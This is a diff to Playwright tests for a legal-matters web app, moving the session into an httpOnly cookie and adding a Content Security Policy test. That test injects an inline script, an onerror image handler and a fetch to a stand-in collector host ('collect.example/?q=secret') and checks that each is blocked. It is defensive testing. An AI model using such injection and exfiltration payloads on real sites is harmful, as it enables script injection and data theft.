@@ -29,6 +29,9 @@ async function newMatter(page: Page, title: string) {
 const tab = (page: Page, name: string) => page.locator(".tabs").getByRole("button", { name, exact: true }).click();
 
 test.beforeEach(({ page }) => {
+  page.on("console", (m) => {
+    if (/Content Security Policy/i.test(m.text())) throw new Error(m.text());
+  });
   page.on("pageerror", (e) => {
     throw e;
   });
@@ -91,10 +94,14 @@ test("invite a colleague, who sees nothing until a matter is shared", async ({ p
 
 test("signing out ends the session on the server", async ({ page }) => {
   await register(page);
-  const token = await page.evaluate(() => localStorage.getItem("vidhi.token"));
+  const kept = await page.context().cookies(`${API}/api`);
+  expect(kept.map((c) => [c.name, c.httpOnly, c.sameSite])).toEqual([["vidhi_session", true, "Strict"]]);
+  expect(await page.evaluate(() => JSON.stringify(localStorage) + document.cookie)).not.toContain(kept[0].value);
   await page.getByRole("button", { name: "Sign out" }).click();
   await expect(page).toHaveURL(/login/);
-  await page.evaluate((t) => localStorage.setItem("vidhi.token", t!), token);
+  expect(await page.context().cookies(`${API}/api`)).toEqual([]);
+  await page.context().addCookies(kept); // a copy of the cookie is worth nothing now
+  await page.evaluate(() => localStorage.setItem("vidhi.signed-in", "x"));
   await page.goto("/matters");
   await expect(page).toHaveURL(/login/);
 });
@@ -114,7 +121,7 @@ test("account page: authenticator set-up starts and sessions are listed", async 
 test("research: sections, citations and a warning about later treatment", async ({ page, request }) => {
   await register(page, "Corpus team", PLATFORM_ADMIN);
   grantPlatformAdmin(PLATFORM_ADMIN);
-  const headers = { Authorization: `Bearer ${await page.evaluate(() => localStorage.getItem("vidhi.token"))}` };
+  const headers = { Authorization: `Bearer ${(await page.context().cookies(`${API}/api`))[0].value}` };
   const source = await (await request.post(`${API}/api/corpus/sources`, { headers, data: { name: "Invented material", terms_review_date: "2026-12-01", commercial_use: "allowed" } })).json();
   const add = async (fields: Record<string, string>, pages: string[][]) => {
     const form = new FormData();
@@ -344,4 +351,34 @@ test("assistant: a plan waits for review before it writes a document", async ({ 
   await expect(page.locator(".document")).toContainText("Invoice HY/2231");
   await page.getByRole("button", { name: "Ask for a second reading" }).click();
   await expect(page.getByText("there was no second reading", { exact: false })).toBeVisible({ timeout: 30_000 });
+});
+
+test("the page runs only its own scripts, and still opens an original file", async ({ page, context }) => {
+  const r = await page.goto("/login");
+  expect(r!.headers()["content-security-policy"]).toMatch(/script-src 'self' 'nonce-[^']+';/);
+  const probe = await context.newPage(); // without the check above for blocked content
+  await probe.goto("/login");
+  const ran = await probe.evaluate(async () => {
+    const s = document.createElement("script");
+    s.textContent = "window.injected = true";
+    document.body.append(s);
+    const img = document.createElement("img");
+    img.setAttribute("onerror", "window.injected = true");
+    img.src = "https://collect.example/?q=secret";
+    document.body.append(img);
+    const sent = await fetch("https://collect.example/").then(() => true, () => false);
+    await new Promise((f) => setTimeout(f, 300));
+    return [(window as unknown as { injected?: boolean }).injected ?? false, sent];
+  });
+  expect(ran).toEqual([false, false]);
+
+  await register(page);
+  await newMatter(page, "Original");
+  await tab(page, "Documents");
+  await page.locator('input[type="file"]').setInputFiles({ name: "order.pdf", mimeType: "application/pdf", buffer: pdf([["THE ORIGINAL ORDER"]]) });
+  await expect(page.getByText("ready", { exact: true })).toBeVisible({ timeout: 30_000 });
+  const popup = context.waitForEvent("page");
+  await page.getByRole("button", { name: "Original", exact: true }).click();
+  const opened = await popup;
+  expect(await opened.evaluate(() => document.contentType)).toBe("application/pdf");
 });
